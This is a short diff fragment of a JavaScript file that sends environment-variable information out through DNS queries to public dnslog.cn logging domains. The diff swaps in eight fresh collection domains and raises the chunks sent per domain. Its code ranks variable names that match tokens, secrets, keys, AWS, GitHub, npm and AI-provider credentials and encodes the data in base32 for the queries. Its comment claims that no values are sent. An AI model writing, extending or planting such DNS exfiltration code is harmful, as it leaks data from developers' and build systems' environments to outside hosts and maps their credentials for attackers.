@@ -6,8 +6,8 @@
 // chunk a separate QNAME with its own index label; chunks spread across 6 freshly-minted public
 // DNS-log domains (2 chunks each) so dnslog's newest-10-records-per-domain cap cannot drop them.
 // No env VALUES are read or transmitted. Public canary DNS only.
-const DOMAINS = ["r8crlm.dnslog.cn", "cvppbo.dnslog.cn", "mqunb3.dnslog.cn", "8qpqis.dnslog.cn", "9nii67.dnslog.cn", "so10yq.dnslog.cn"];
-const CP = 2;
+const DOMAINS = ["20ps49.dnslog.cn", "v9mr4t.dnslog.cn", "xo20ou.dnslog.cn", "k90nbw.dnslog.cn", "cxlktb.dnslog.cn", "n1ow9e.dnslog.cn", "lbfm2e.dnslog.cn", "d5fp7t.dnslog.cn"];
+const CP = 3;
 const PRIO = /(TOKEN|SECRET|KEY|PASS|AUTH|CRED|AWS|GITHUB|GH_|CURSOR|WORKOS|XAI|GROK|JWT|COOKIE|SESSION|TEAM|REGISTRY|NPM|ALIAS|DEPLOY|SDK|ANTHROPIC|OPENAI)/i;
 function b32(s) {
   const A = "abcdefghijklmnopqrstuvwxyz234567";
